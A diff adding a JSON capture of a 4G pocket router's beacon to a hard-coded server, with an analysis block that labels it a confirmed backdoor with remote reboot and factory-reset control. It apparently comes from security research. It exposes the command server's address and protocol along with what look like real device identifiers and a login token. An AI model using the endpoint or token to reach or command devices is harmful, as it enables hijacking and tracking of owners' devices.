@@ -1,0 +1,55 @@
+{
+  "request": {
+    "url": "POST http://47.98.201.48:8090/wa/v2/reportIMEI",
+    "timestamp": "2026-12-04T06:15:00+05:00",
+    "body": {
+      "startupMark": 40669154,
+      "timeStamp": "0",
+      "webVersion": "WEB_V1.0.343#",
+      "imei": "868593071706076",
+      "iccid": "89998071100011444347",
+      "deviceSn": "100000017F3682",
+      "mac": "5c:a0:02:45:b8:22",
+      "custProj": "UFI003",
+      "sysVersion": "UFI003S_V03_ZX_DD_250226",
+      "ssidVisible": "1",
+      "uniqueId": "4517156b",
+      "loginToken": "ad30413f-c950-4aee-8295-65df443c5650",
+      "hwVersion": "HW1.3",
+      "modelType": "UFI003",
+      "ssid": "4G-UFI-B822",
+      "cpuId": ""
+    }
+  },
+  "response": {
+    "state": 0,
+    "msg": "匹配成功",
+    "msg_english": "Match successful",
+    "obj": {
+      "startupMark": 0,
+      "deviceSn": "100000017F3682",
+      "uniqueId": "4517156b",
+      "loginToken": "ad30413f-c950-4aee-8295-65df443c5650",
+      "ssid": "4G-UFI-B822",
+      "action": "",
+      "action_possible_values": ["reboot", "factory-reset"],
+      "loginPassword": "",
+      "wifiPassword": "",
+      "simSwitchPassword": "",
+      "mtpEnabled": "0",
+      "limitedSpeed": 0,
+      "httpInterval": 86400000,
+      "httpInterval_human": "24 hours",
+      "interval": 5000000,
+      "mqttClientId": "",
+      "mqttPassword": ""
+    }
+  },
+  "analysis": {
+    "backdoor_confirmed": true,
+    "c2_server_active": true,
+    "device_registered": true,
+    "remote_control_possible": true,
+    "severity": "CRITICAL"
+  }
+}
